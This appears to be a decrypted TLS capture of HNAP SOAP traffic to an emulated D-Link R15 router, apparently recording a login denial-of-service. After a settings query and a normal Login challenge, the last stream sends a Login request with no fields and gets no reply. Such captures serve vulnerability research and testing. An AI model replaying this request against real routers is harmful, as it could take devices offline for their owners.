@@ -1,0 +1,85 @@
+# decrypted TLS transcript
+# capture: r15-login-dos.pcap (host loopback, published container port)
+
+
+===================================================================
+Follow: tls,ascii
+Filter: tls.stream eq 0
+Node 0: 127.0.0.1:55131
+Node 1: 127.0.0.1:51048
+	521
+POST /DHMAPI/ HTTP/1.0
+Host: 127.0.0.1
+Content-Type: text/xml; charset=utf-8
+SOAPAction: "http://purenetworks.com/HNAP1/GetDeviceSettings"
+API-Action: GetDeviceSettings
+Content-Length: 324
+
+<?xml version="1.0" encoding="utf-8"?><soap:Envelope xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema" xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/"><soap:Body><GetDeviceSettings xmlns="http://purenetworks.com/HNAP1/"></GetDeviceSettings></soap:Body></soap:Envelope>
+300
+HTTP/1.1 200 OK
+Content-Type: text/xml; charset=UTF-8
+Content-Disposition: attachment;
+Retry-After: 0
+Content-Length: 7112
+API-Content: null
+Keep-Alive: timeout=10, max=32
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+X-XSS-Protection: 1; mode=block
+Connection: Keep-Alive
+
+
+1400
+<?xml version="1.0" encoding="utf-8"?><soap:Envelope xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema" xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/"><soap:Body><GetDeviceSettingsResponse><GetDeviceSettingsResult>OK</GetDeviceSettingsResult><Type>WirelessRouter</Type><DeviceName>R15</DeviceName><VendorName>D-Link</VendorName><ModelDescription>R15</ModelDescription><ModelName>ModelName not found)</ModelName><BundleName>ModelName not found)</BundleName><FirmwareVersion>1.22.01</FirmwareVersion><FirmwareVariant>Default</FirmwareVariant><FirmwareRegion>Default</FirmwareRegion><LatestFirmwareVersion></LatestFirmwareVersion><BuildTime>2025-09-05T18:00:00</BuildTime><RequireLevel>0</RequireLevel><HardwareVersion></HardwareVersion><PresentationURL>https://-0000.local/</PresentationURL><CAPTCHA>false</CAPTCHA><IsFullPauseInternet>false</IsFullPauseInternet><BackOff>0</BackOff><LockRemaining>0</LockRemaining><BackOffRemaining>5</BackOffRemaining><SharePortStatus>false</SharePortStatus><SSL>true</SSL><HttpRedirect>false</HttpRedirect><SOAPActions><string>GetIntellgentChannelSettings</string><string>SetIntellgentChannelSettings</string><string>DelUserSettings</string><string>GetUsersSettings</string><string>SetUsersSettings</string><string>GetTimeSettings</string><string>SetTimeSettings</string><string>GetSmartconnectSettings</string
+===================================================================
+
+
+===================================================================
+Follow: tls,ascii
+Filter: tls.stream eq 1
+Node 0: 127.0.0.1:55131
+Node 1: 127.0.0.1:51049
+	554
+POST /DHMAPI/ HTTP/1.0
+Host: 127.0.0.1
+Content-Type: text/xml; charset=utf-8
+SOAPAction: "http://purenetworks.com/HNAP1/Login"
+API-Action: Login
+Content-Length: 381
+
+<?xml version="1.0" encoding="utf-8"?><soap:Envelope xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema" xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/"><soap:Body><Login xmlns="http://purenetworks.com/HNAP1/"><Action>request</Action><Username>Admin</Username><LoginPassword></LoginPassword></Login></soap:Body></soap:Envelope>
+299
+HTTP/1.1 200 OK
+Content-Type: text/xml; charset=UTF-8
+Content-Disposition: attachment;
+Retry-After: 0
+Content-Length: 586
+API-Content: null
+Keep-Alive: timeout=10, max=32
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+X-XSS-Protection: 1; mode=block
+Connection: Keep-Alive
+
+
+586
+<?xml version="1.0" encoding="utf-8"?><soap:Envelope xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema" xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/"><soap:Body><LoginResponse><LoginResult>OK</LoginResult><Challenge>Wys2Q5ErgV6ppIIRIeisRLffttR7KBHoPR5SA4Z8</Challenge><Cookie>G7W4uKpr1YpwvLEeDHe6Rhsd</Cookie><PublicKey>KjhHwpF3Md3mOjON9m0ABFWGhrHd6xZ3UB7Ey19q</PublicKey><BackOff>0</BackOff><Crypto>SHA256</Crypto><LockRemaining>0</LockRemaining><BackOffRemaining>5</BackOffRemaining></LoginResponse></soap:Body></soap:Envelope>
+===================================================================
+
+
+===================================================================
+Follow: tls,ascii
+Filter: tls.stream eq 2
+Node 0: 127.0.0.1:55131
+Node 1: 127.0.0.1:51050
+	473
+POST /DHMAPI/ HTTP/1.0
+Host: 127.0.0.1
+Content-Type: text/xml; charset=utf-8
+SOAPAction: "http://purenetworks.com/HNAP1/Login"
+API-Action: Login
+Content-Length: 300
+
+<?xml version="1.0" encoding="utf-8"?><soap:Envelope xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema" xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/"><soap:Body><Login xmlns="http://purenetworks.com/HNAP1/"></Login></soap:Body></soap:Envelope>
+===================================================================
